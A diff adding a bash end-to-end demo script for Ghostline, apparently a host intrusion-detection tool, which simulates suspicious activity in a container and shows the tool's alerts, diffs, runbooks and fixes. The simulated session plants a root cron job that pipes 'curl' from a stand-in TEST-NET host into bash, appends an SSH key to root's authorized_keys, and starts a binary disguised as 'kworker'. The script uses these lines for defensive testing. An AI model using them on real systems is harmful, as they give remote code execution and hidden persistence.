@@ -1,0 +1,98 @@
+#!/usr/bin/env bash
+# The demo story, run inside a disposable container by e2e/run-demo.sh:
+# install -> learn -> a human makes changes over "SSH" -> something with no
+# human session plants a cron job -> Ghostline traces each change.
+# Everything here is fake: the IPs are documentation ranges (TEST-NET) and
+# nothing is downloaded or executed from them.
+set -euo pipefail
+G=/usr/local/bin/ghostline
+
+# A fresh server has these already; the slim image does not.
+mkdir -p /srv /etc/ssh /etc/cron.d /var/spool/cron/crontabs /root/.ssh
+printf '#Port 22\nPermitRootLogin no\n' > /etc/ssh/sshd_config
+# A "private release" the human will download from the web server below.
+cp /bin/sleep /srv/sync-agent
+
+echo "== install (learning for 8s, no service manager in this container)"
+$G install --learn 8s --no-service --listen "${LISTEN:-127.0.0.1:7717}"
+# Send alerts and decisions to a local webhook receiver, as a team would to Slack.
+$G test-receiver --http 127.0.0.1:9099 --smtp "" --secret demo-secret >/var/log/receiver.log 2>&1 &
+python3 - <<'PY'
+import json
+p = "/etc/ghostline/config.json"
+c = json.load(open(p))
+c["webhooks"] = [{"url": "http://127.0.0.1:9099/hook", "format": "json", "secret": "demo-secret"}]
+json.dump(c, open(p, "w"), indent=2)
+PY
+$G agent --ebpf off >/var/log/ghostline.log 2>&1 &
+sleep 11
+$G status
+
+echo "== a human session (simulated SSH login from 10.0.0.5)"
+cat > /tmp/session.txt <<'S'
+cd /srv
+ls
+python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &
+sleep 3
+mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/crontabs/root
+export API_TOKEN=supersecret123
+curl -s -H "Authorization: Bearer abcdef123456" http://127.0.0.1:8088/ >/dev/null || true
+mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' >> /root/.ssh/authorized_keys
+sed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config
+mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme/sync-agent')" && chmod +x /opt/acme/sync-agent
+/opt/acme/sync-agent 600 >/dev/null 2>&1 &
+sleep 4
+exit
+S
+
+
+SSH_CONNECTION="10.0.0.5 51234 10.0.0.10 22" SSH_TTY=/dev/pts/3 USER=root script -qfc "bash -i" /dev/null < /tmp/session.txt >/dev/null 2>&1 || true
+
+echo "== no human session: a background job plants a cron file and starts a hidden binary"
+(setsid bash -c 'sleep 1; echo "* * * * * root /tmp/.cache/kworker" > /etc/cron.d/sysupdate; mkdir -p /tmp/.cache; cp /bin/sleep /tmp/.cache/kworker; exec /tmp/.cache/kworker 600' </dev/null >/dev/null 2>&1 &)
+sleep 8
+
+echo "== results"
+$G alerts
+for id in $($G alerts --json | python3 -c 'import json,sys; print(" ".join(str(a["id"]) for a in json.load(sys.stdin)))'); do
+  echo; $G show "$id"
+done
+echo; echo "== timeline"; $G timeline --since 10m
+echo; echo "== commands"; $G commands --since 10m --all
+echo; echo "== diffs"; $G diffs
+first_diff=$($G diffs | awk '/^#/{print substr($1,2); exit}')
+[ -n "$first_diff" ] && $G diff "$first_diff"
+echo; echo "== runbook from the session"
+ids=$($G commands --since 10m | awk '{print substr($1,2)}' | tr '\n' ' ')
+$G runbook create --title "Incident: rogue cron job" $ids
+$G runbook export 1 --format md
+$G runbook export 1 --format sh | head -20
+echo; echo "== reject the cron alert and see the fix"
+cron_id=$($G alerts --json | python3 -c 'import json,sys; print(next(a["id"] for a in json.load(sys.stdin) if a["rule"]=="cron-download-exec"))')
+$G reject "$cron_id" --note "not ours"
+$G fix "$cron_id"
+echo; echo "== approve the web server port for this app"
+port_id=$($G alerts --json | python3 -c 'import json,sys; print(next(a["id"] for a in json.load(sys.stdin) if a["entity"]["kind"]=="listener"))')
+$G approve "$port_id" --scope app --for 7d --note "temporary file server"
+sleep 3
+$G alerts --all | head -30
+$G baseline | grep -E "approved|rejected"
+echo; echo "== explain the disguised process"; $G explain kworker || true
+echo; echo "== explain the downloaded tool"; $G explain sync-agent || true
+echo; echo "== describe it for the team"
+$G describe sync-agent "Syncs /srv to the backup bucket. Owned by the ops team."
+$G explain sync-agent | head -8
+echo; echo "== tamper: remove the command hook from /etc/bash.bashrc, then stop the agent"
+sed -i '/# >>> ghostline >>>/,/# <<< ghostline <<</d' /etc/bash.bashrc
+sleep 12
+$G alerts | grep -i "ghostline" || true
+agent_pid=$(for p in /proc/[0-9]*; do c=$(tr '\0' ' ' < $p/cmdline 2>/dev/null || true); case "$c" in *"ghostline agent"*) echo ${p#/proc/};; esac; done | head -1)
+kill -TERM "$agent_pid"; sleep 3
+echo; echo "== what the team's webhook received"
+grep -oE 'X-Ghostline-Event: [a-z.]+|signature (valid|INVALID)' /var/log/receiver.log | sort | uniq -c
+grep -oE '"(title|decided_by)": "[^"]*"' /var/log/receiver.log | sort -u
+$G agent --ebpf off >>/var/log/ghostline.log 2>&1 &
+sleep 3
+echo; echo "== doctor"; $G doctor || true
+echo; echo "== agent log"; tail -5 /var/log/ghostline.log
+if [ -n "${KEEP:-}" ]; then echo "== keeping the container up for the dashboard"; sleep infinity; fi
